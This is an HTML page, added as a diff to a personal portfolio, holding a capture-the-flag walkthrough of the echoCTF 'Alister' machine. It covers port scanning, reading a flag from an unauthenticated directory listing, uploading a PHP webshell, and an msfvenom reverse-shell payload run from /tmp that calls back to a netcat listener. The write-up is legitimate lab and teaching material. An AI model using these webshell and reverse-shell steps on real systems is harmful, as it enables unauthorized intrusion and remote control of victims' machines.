@@ -1,0 +1,160 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Alister (echoCTF) &mdash; SAMPSON QUARMY, SOKPOLI</title>
+  <meta name="description" content="echoCTF Alister walkthrough: port discovery, file exposure across ports 5244 and 1337, PHP webshell upload, and ELF reverse shell.">
+  <link rel="stylesheet" href="../../../assets/css/main.css">
+</head>
+<body class="theme-ctf">
+  <div class="wrap">
+    <nav class="topbar" aria-label="Primary">
+      <a class="brand" href="../../../index.html">SAMPSON QUARMY, SOKPOLI <span class="handle">/@_0&times;h4sh</span></a>
+      <div class="nav-links">
+        <a href="../../../index.html">Overview</a>
+        <a href="../../../security/index.html">Security</a>
+        <a href="../../../engineering/index.html">Engineering</a>
+        <a href="../../index.html" aria-current="page">CTFs</a>
+      </div>
+    </nav>
+
+    <div class="crumb">
+      <a href="../../../security/index.html#ctfs">Security</a> /
+      <a href="../../index.html">CTFs</a> /
+      echoCTF / Alister
+    </div>
+
+    <article class="writeup">
+      <div class="eyebrow">echoCTF &middot; Intermediate &middot; Linux</div>
+      <h1>Alister</h1>
+      <p>
+        Alister pairs an open file-management interface on port 5244 with an unauthenticated directory
+        listing on port 1337, allowing direct file access, PHP web shell upload, and a reverse shell foothold.
+      </p>
+
+      <blockquote>
+        <strong>Hint:</strong> <em>Are you A-listed? Well, not to worry; this has nothing to do with that...</em><br>
+        <strong>Target profile:</strong> Intermediate, rootable, timed challenge &middot; 5 flags (1 Other, 2 System, 1 Environment, 1 Root) &middot; 2 services.
+      </blockquote>
+
+      <h2>Initial Enumeration</h2>
+
+      <h3>1. Fast Port Scanning with RustScan</h3>
+      <p>Started with RustScan to locate open ports quickly under the timed challenge window:</p>
+      <pre><code>rustscan -a 10.0.160.56 --ulimit 5000 -b 4</code></pre>
+      <figure>
+        <img src="rustscan.png" alt="RustScan output showing ports 1337 and 5244 open">
+        <figcaption>RustScan identifying ports 1337 and 5244.</figcaption>
+      </figure>
+
+      <h3>2. Detailed Service Scan with Nmap</h3>
+      <p>Followed up with Nmap against the two discovered ports:</p>
+      <pre><code>nmap -p 1337,5244 -Pn 10.0.160.56</code></pre>
+      <figure>
+        <img src="nmap.png" alt="Nmap scan results for ports 1337 and 5244">
+        <figcaption>Nmap service scan on ports 1337 and 5244.</figcaption>
+      </figure>
+
+      <h3>3. Exploring Ports 5244 and 1337</h3>
+      <ul>
+        <li>
+          <strong>Port 5244</strong> hosts a web directory management interface containing a <code>public</code> folder
+          with a file named <code>ETSCTF.html</code>.
+        </li>
+        <li>
+          <strong>Port 1337</strong> returns an array-style directory listing of the exact same <code>public</code>
+          folder without authentication.
+        </li>
+      </ul>
+
+      <figure>
+        <img src="port5244-web.png" alt="Landing page on port 5244">
+        <figcaption>Directory management landing page on port 5244.</figcaption>
+      </figure>
+
+      <figure>
+        <img src="port5244-web_public.png" alt="Public folder contents on port 5244 showing ETSCTF.html">
+        <figcaption>Contents of the public folder on port 5244.</figcaption>
+      </figure>
+
+      <figure>
+        <img src="port1337-web.png" alt="Directory listing on port 1337">
+        <figcaption>Array-style file listing exposed on port 1337.</figcaption>
+      </figure>
+
+      <h2>First Flag Discovery</h2>
+      <p>
+        Requesting <code>http://10.0.160.56:1337/public/ETSCTF.html</code> directly served the file and yielded the first flag.
+      </p>
+      <figure>
+        <img src="etsctf_content.png" alt="ETSCTF.html response showing the first flag">
+        <figcaption>Flag retrieved from 1337/public/ETSCTF.html.</figcaption>
+      </figure>
+
+      <h2>Web Shell Upload and Access</h2>
+      <p>
+        Because port 5244 allows uploads into <code>public</code> and port 1337 executes/serves files directly from that
+        path, I uploaded <a href="https://github.com/WhiteWinterWolf/wwwolf-php-webshell" target="_blank" rel="noopener">wwwolf-php-webshell</a>
+        (<code>wwwolf.php</code>) through the port 5244 file manager.
+      </p>
+
+      <figure>
+        <img src="wwwolf_5244.png" alt="Uploading wwwolf.php via port 5244">
+        <figcaption>Upload via the port 5244 file manager.</figcaption>
+      </figure>
+
+      <figure>
+        <img src="wwwolf_1337.png" alt="wwwolf.php visible on port 1337 listing">
+        <figcaption>Uploaded shell listed on port 1337.</figcaption>
+      </figure>
+
+      <p>Accessing <code>http://10.0.160.56:1337/public/wwwolf.php</code> opened the interactive web shell:</p>
+      <figure>
+        <img src="wwwolf_1337_1.png" alt="wwwolf PHP webshell interface in browser">
+        <figcaption>Web shell active at /public/wwwolf.php.</figcaption>
+      </figure>
+
+      <p>Running <code>uname -a</code> confirmed a Linux x86_64 target:</p>
+      <figure>
+        <img src="uname-a.png" alt="uname -a output in wwwolf webshell">
+        <figcaption>System architecture verified with uname -a.</figcaption>
+      </figure>
+
+      <h2>Establishing a Reverse Shell</h2>
+      <p>Generated an ELF reverse shell payload with <code>msfvenom</code>:</p>
+      <pre><code>msfvenom -p linux/x64/shell_reverse_tcp LHOST=&lt;your_ip&gt; LPORT=9999 -f elf -o rshell.elf</code></pre>
+      <figure>
+        <img src="msfvenom.png" alt="msfvenom generating rshell.elf">
+        <figcaption>Generating rshell.elf with msfvenom.</figcaption>
+      </figure>
+
+      <p>Started a Netcat listener locally on port 9999:</p>
+      <pre><code>nc -lvnp 9999</code></pre>
+      <figure>
+        <img src="nc.png" alt="Netcat listener waiting on port 9999">
+        <figcaption>Local listener ready on port 9999.</figcaption>
+      </figure>
+
+      <p>Uploaded <code>rshell.elf</code> to <code>/tmp/</code> via the web shell upload control, marked it executable, and ran it:</p>
+      <figure>
+        <img src="tmp-upload.png" alt="Uploading rshell.elf to /tmp via the webshell">
+        <figcaption>Uploading rshell.elf to /tmp/.</figcaption>
+      </figure>
+
+      <pre><code>chmod +x /tmp/rshell.elf
+/tmp/rshell.elf</code></pre>
+      <p>The payload connected back to the listener on port 9999, giving an interactive shell on the target.</p>
+    </article>
+
+    <footer>
+      <span>SAMPSON QUARMY, SOKPOLI &middot; echoCTF &middot; Alister</span>
+      <div class="footer-links">
+        <a href="../../index.html">All CTFs</a>
+        <a href="../../../security/index.html#ctfs">Security Portfolio</a>
+      </div>
+    </footer>
+  </div>
+  <script src="../../../assets/js/site.js"></script>
+</body>
+</html>
